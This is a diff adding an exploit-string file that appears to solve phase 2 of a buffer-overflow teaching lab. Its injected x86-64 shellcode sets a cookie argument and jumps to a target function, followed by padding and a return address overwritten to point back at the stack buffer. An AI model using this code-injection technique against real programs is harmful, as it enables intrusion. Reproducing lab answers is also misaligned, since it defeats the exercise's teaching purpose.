@@ -1,0 +1,19 @@
+/* Phase 2: Call touch2 with cookie as argument */
+/* Injected code at buffer start (0x5561dc88) */
+/* Cookie: 0x59b997fa */
+/* touch2: 0x555555555b3e */
+
+/* Injected code (19 bytes) */
+48 c7 c7 fa 97 b9 59    /* mov $0x59b997fa,%rdi */
+48 b8 3e 5b 55 55 55    /* movabs $0x555555555b3e,%rax */
+55 00 00 
+50                      /* push %rax */
+c3                      /* ret */
+
+/* Padding to fill 40 bytes total (40 - 19 = 21 bytes) */
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00
+
+/* Return address: buffer start where injected code is (0x5561dc88) */
+88 dc 61 55 00 00 00 00
